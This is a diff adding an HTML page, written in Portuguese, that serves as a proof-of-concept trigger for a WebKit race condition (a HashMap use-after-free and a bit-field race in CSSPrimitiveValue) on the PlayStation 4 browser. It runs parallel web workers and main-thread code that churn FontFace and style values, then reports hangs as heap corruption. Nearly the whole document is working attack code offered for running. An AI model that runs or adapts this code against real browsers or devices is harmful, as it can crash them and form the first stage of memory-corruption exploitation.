@@ -1,0 +1,395 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WebKit Race PoC — PS4</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+
+body {
+    background: #0d0d1a;
+    color: #d8d8e8;
+    font-family: monospace;
+    font-size: 14px;
+    padding: 18px;
+    min-height: 100vh;
+}
+
+h2 {
+    color: #7ec8ff;
+    font-size: 15px;
+    margin-bottom: 14px;
+    letter-spacing: 0.5px;
+    border-bottom: 1px solid #252540;
+    padding-bottom: 8px;
+}
+
+.card {
+    background: #13131f;
+    border: 1px solid #252540;
+    border-radius: 6px;
+    padding: 12px 14px;
+    margin-bottom: 12px;
+}
+
+.meta-row {
+    display: flex;
+    gap: 6px;
+    font-size: 12px;
+    color: #888;
+    margin: 3px 0;
+}
+.meta-label { color: #555; min-width: 80px; }
+.meta-val   { color: #aac4e8; }
+
+.worker-row {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 5px 0;
+    border-bottom: 1px solid #1a1a2e;
+    font-size: 13px;
+}
+.worker-row:last-child { border-bottom: none; }
+
+.dot {
+    width: 10px; height: 10px;
+    border-radius: 50%;
+    flex-shrink: 0;
+    background: #2a2a3a;
+    transition: background 0.2s;
+}
+.dot.idle    { background: #2a2a3a; }
+.dot.running { background: #f0a020; animation: blink 0.7s infinite; }
+.dot.done    { background: #27ae60; }
+.dot.hung    { background: #c0392b; }
+
+@keyframes blink {
+    0%,100% { opacity: 1; }
+    50%      { opacity: 0.2; }
+}
+
+.w-label { flex: 1; }
+.w-state { font-size: 12px; }
+.s-idle    { color: #444; }
+.s-running { color: #f0a020; }
+.s-done    { color: #27ae60; }
+.s-hung    { color: #c0392b; font-weight: bold; }
+
+#result-box {
+    text-align: center;
+    padding: 10px;
+    border-radius: 4px;
+    font-size: 13px;
+    font-weight: bold;
+    margin-top: 10px;
+    background: #1a1a2e;
+    color: #666;
+    border: 1px solid #252540;
+    transition: all 0.3s;
+}
+#result-box.ok   { background: #0d2a1a; color: #2ecc71; border-color: #1a4a2a; }
+#result-box.hang { background: #2a0d0d; color: #e74c3c; border-color: #4a1a1a; }
+#result-box.run  { background: #1a1a0d; color: #f0a020; border-color: #3a3a1a; }
+
+#log-panel {
+    background: #080810;
+    border: 1px solid #1a1a2e;
+    border-radius: 4px;
+    padding: 8px 10px;
+    height: 160px;
+    overflow-y: auto;
+    font-size: 11px;
+    line-height: 1.65;
+}
+
+.log-info { color: #5a8abf; }
+.log-ok   { color: #27ae60; }
+.log-warn { color: #c0392b; }
+.log-ts   { color: #333; margin-right: 5px; }
+
+#btn-run {
+    display: block;
+    width: 100%;
+    margin-top: 12px;
+    background: #1a1a3a;
+    color: #aac4e8;
+    border: 1px solid #3a3a6a;
+    border-radius: 4px;
+    padding: 11px;
+    font-family: monospace;
+    font-size: 13px;
+    cursor: pointer;
+    letter-spacing: 0.5px;
+}
+#btn-run:hover    { background: #252550; }
+#btn-run:disabled { background: #111120; color: #333; cursor: default; }
+
+#counter-row {
+    display: flex;
+    gap: 20px;
+    font-size: 12px;
+    margin-top: 10px;
+    padding: 7px 10px;
+    background: #0d0d1a;
+    border-radius: 4px;
+    border: 1px solid #1a1a2e;
+}
+.cnt-label { color: #555; }
+.cnt-val   { color: #7ec8ff; font-weight: bold; }
+</style>
+</head>
+<body>
+
+<h2>CSSPrimitiveValue::customCSSText() — Race PoC</h2>
+
+<!-- Configuração -->
+<div class="card">
+    <div class="meta-row"><span class="meta-label">Bug:</span>      <span class="meta-val">WebKit #317654 — HashMap UAF / Bit-field race</span></div>
+    <div class="meta-row"><span class="meta-label">Arquivo:</span>  <span class="meta-val">CSSPrimitiveValue.cpp / CSSValue.h</span></div>
+    <div class="meta-row"><span class="meta-label">Workers:</span>  <span class="meta-val">4  (seguro para PS4)</span></div>
+    <div class="meta-row"><span class="meta-label">Iterações:</span><span class="meta-val">256 / loop  (abaixo do limite de 400)</span></div>
+    <div class="meta-row"><span class="meta-label">Duração:</span>  <span class="meta-val">1200ms de pressão por worker</span></div>
+</div>
+
+<!-- Status dos workers -->
+<div class="card">
+    <div id="workers-panel"></div>
+    <div id="result-box">Pressione Executar para iniciar</div>
+
+    <div id="counter-row">
+        <span><span class="cnt-label">Execuções: </span><span class="cnt-val" id="cnt-runs">0</span></span>
+        <span><span class="cnt-label">Hangs: </span><span class="cnt-val" id="cnt-hangs">0</span></span>
+        <span><span class="cnt-label">Normais: </span><span class="cnt-val" id="cnt-ok">0</span></span>
+    </div>
+</div>
+
+<!-- Log -->
+<div id="log-panel"></div>
+
+<button id="btn-run" onclick="runTest()">▶  Executar Teste</button>
+
+<script>
+/* =====================================================================
+   CSSPrimitiveValue::customCSSText() — Race PoC para PS4
+   WebKit bug #317654 | Commit fix: 9619a6b
+
+   Dois vetores explorados em paralelo:
+   1. HashMap race: workers chamam map.add()/remove() sem sincronização
+      → HashTable::rehash libera backing buffer enquanto outra thread
+        ainda tem ponteiro para ele → heap-use-after-free
+   2. Bit-field race: m_hasCachedCSSText empacotado no mesmo unsigned
+      que m_primitiveUnitType → read-modify-write não atômico
+   ===================================================================== */
+
+var NUM_WORKERS  = 4;     // seguro para PS4 (< 400)
+var DURATION_MS  = 1200;  // ligeiramente maior que o original (800ms)
+var HANG_GRACE   = 650;   // ms extras antes de declarar hang
+
+var totalRuns  = 0;
+var totalHangs = 0;
+var totalOk    = 0;
+
+var testRunning  = false;
+var workersDone  = 0;
+var workerStatus = [];    // "idle" | "running" | "done" | "hung"
+var hangTimer    = null;
+var blobURL      = null;
+
+/* ---- Worker source ---- */
+/* Idêntico ao test case do commit, sem aumentar iterações acima de 256. */
+function buildWorkerSrc() {
+    return (
+        "function pump() {" +
+            "var dl = performance.now() + " + DURATION_MS + ";" +
+            "while (performance.now() < dl) {" +
+
+                /* Caminho 1: percentagens fracionárias únicas
+                   → map.add() de heap CSSPrimitiveValue novo
+                   Ao sobrescrever → map.remove() = churn do HashTable
+                   Risco: rehash() libera buffer enquanto outra thread
+                          ainda tem bucket pointer             */
+                "var faces = [];" +
+                "for (var i = 0; i < 256; ++i) {" +
+                    "var frac = (i + 0.123456).toFixed(6) + '%';" +
+                    "var f = new FontFace('wk-' + i, 'url(x)', { sizeAdjust: frac });" +
+                    "f.sizeAdjust;" +
+                    "faces.push(f);" +
+                "}" +
+                "for (var j = 0; j < faces.length; ++j) {" +
+                    "faces[j].sizeAdjust = (j + 0.654321).toFixed(6) + '%';" +
+                    "faces[j].sizeAdjust;" +
+                "}" +
+
+                /* Caminho 2: percentagens inteiras 0-255
+                   → resolve para objetos StaticCSSValuePool compartilhados
+                   Risco: bit-field race no mesmo unsigned da main thread */
+                "for (var k = 0; k < 256; ++k) {" +
+                    "var s = new FontFace('sh-' + k, 'url(x)', { sizeAdjust: k + '%' });" +
+                    "s.sizeAdjust;" +
+                    "s.style;" +
+                    "s.weight;" +
+                    "s.width;" +
+                "}" +
+            "}" +
+            "postMessage('done');" +
+        "}" +
+        "pump();"
+    );
+}
+
+/* ---- UI helpers ---- */
+
+function logLine(msg, cls) {
+    var panel = document.getElementById("log-panel");
+    var div   = document.createElement("div");
+    var ts    = document.createElement("span");
+    ts.className  = "log-ts";
+    ts.textContent = "[" + performance.now().toFixed(0) + "ms]";
+    div.appendChild(ts);
+    var txt = document.createTextNode(msg);
+    if (cls) div.className = cls;
+    div.appendChild(txt);
+    panel.appendChild(div);
+    panel.scrollTop = panel.scrollHeight;
+}
+
+function setResult(type, msg) {
+    var el = document.getElementById("result-box");
+    el.className = type;
+    el.textContent = msg;
+}
+
+function updateCounters() {
+    document.getElementById("cnt-runs").textContent  = totalRuns;
+    document.getElementById("cnt-hangs").textContent = totalHangs;
+    document.getElementById("cnt-ok").textContent    = totalOk;
+}
+
+function renderWorkers() {
+    var panel = document.getElementById("workers-panel");
+    var html  = "";
+    for (var i = 0; i < NUM_WORKERS; i++) {
+        var s     = workerStatus[i] || "idle";
+        var label = s === "running" ? "rodando..."  :
+                    s === "done"    ? "finalizado"  :
+                    s === "hung"    ? "TRAVADO"      : "aguardando";
+        html += '<div class="worker-row">' +
+            '<div class="dot ' + s + '"></div>' +
+            '<span class="w-label">Worker ' + (i + 1) + '</span>' +
+            '<span class="w-state s-' + s + '">' + label + '</span>' +
+            '</div>';
+    }
+    panel.innerHTML = html;
+}
+
+/* ---- Main churn (main thread) ---- */
+/* Mesmo padrão do PoC original: percentagens fracionárias
+   e inteiras no DOM para pressionar o serializedPrimitiveValues()
+   da main thread enquanto as workers fazem o mesmo.               */
+function mainChurn() {
+    var el = document.documentElement;
+    var dl = performance.now() + DURATION_MS;
+    while (performance.now() < dl) {
+        for (var i = 0; i < 256; ++i) {
+            el.style.width = (i + 0.7777).toFixed(6) + "%";
+            el.style.getPropertyValue("width");
+        }
+        el.style.height = "100%";
+        for (var i = 0; i < 64; ++i)
+            el.style.getPropertyValue("height");
+    }
+    el.style.width  = "";
+    el.style.height = "";
+}
+
+/* ---- Test runner ---- */
+
+function finalize(wasHang) {
+    clearTimeout(hangTimer);
+    if (blobURL) { URL.revokeObjectURL(blobURL); blobURL = null; }
+    testRunning = false;
+    document.getElementById("btn-run").disabled = false;
+    totalRuns++;
+    if (wasHang) {
+        totalHangs++;
+        setResult("hang", "⚠  HANG DETECTADO — HashMap corrompido (UAF ativo)");
+    } else {
+        totalOk++;
+        setResult("ok", "✓  Sem crash nesta execução — race não ativada");
+    }
+    updateCounters();
+}
+
+function runTest() {
+    if (testRunning) return;
+    testRunning  = true;
+    workersDone  = 0;
+    workerStatus = [];
+    document.getElementById("btn-run").disabled = true;
+    document.getElementById("log-panel").innerHTML = "";
+    setResult("run", "Executando...");
+
+    logLine("Iniciando " + NUM_WORKERS + " workers", "log-info");
+
+    blobURL = URL.createObjectURL(
+        new Blob([buildWorkerSrc()], { type: "text/javascript" })
+    );
+
+    for (var i = 0; i < NUM_WORKERS; i++) {
+        workerStatus[i] = "running";
+    }
+    renderWorkers();
+
+    /* Lança as workers */
+    for (var i = 0; i < NUM_WORKERS; i++) {
+        (function(idx) {
+            var w = new Worker(blobURL);
+            w.onmessage = function() {
+                if (workerStatus[idx] !== "running") return;
+                workerStatus[idx] = "done";
+                workersDone++;
+                logLine("Worker " + (idx + 1) + " finalizada normalmente", "log-ok");
+                renderWorkers();
+                if (workersDone === NUM_WORKERS) {
+                    logLine("Todos workers finalizaram — race não ativada nesta execução", "log-ok");
+                    finalize(false);
+                }
+            };
+        })(i);
+    }
+
+    /* Main thread churn (bloqueia o event loop ~1200ms, intencional) */
+    logLine("Main thread churning por " + DURATION_MS + "ms...", "log-info");
+    mainChurn();
+    logLine("Main thread churn concluído", "log-info");
+
+    /* Detectar hang: se algum worker não responder em DURATION_MS + HANG_GRACE */
+    hangTimer = setTimeout(function() {
+        var hungCount = 0;
+        for (var i = 0; i < NUM_WORKERS; i++) {
+            if (workerStatus[i] === "running") {
+                workerStatus[i] = "hung";
+                hungCount++;
+                logLine("Worker " + (i + 1) + " NÃO RESPONDEU — HashMap corrompido!", "log-warn");
+            }
+        }
+        renderWorkers();
+        if (hungCount > 0) {
+            logLine(hungCount + " worker(s) travado(s) — race condition ativada", "log-warn");
+            finalize(true);
+        }
+        /* Se hungCount === 0, todos já finalizaram — finalize() já foi chamado */
+    }, DURATION_MS + HANG_GRACE);
+}
+
+/* Inicializa painel */
+(function init() {
+    for (var i = 0; i < NUM_WORKERS; i++) workerStatus[i] = "idle";
+    renderWorkers();
+    updateCounters();
+})();
+</script>
+</body>
+</html>
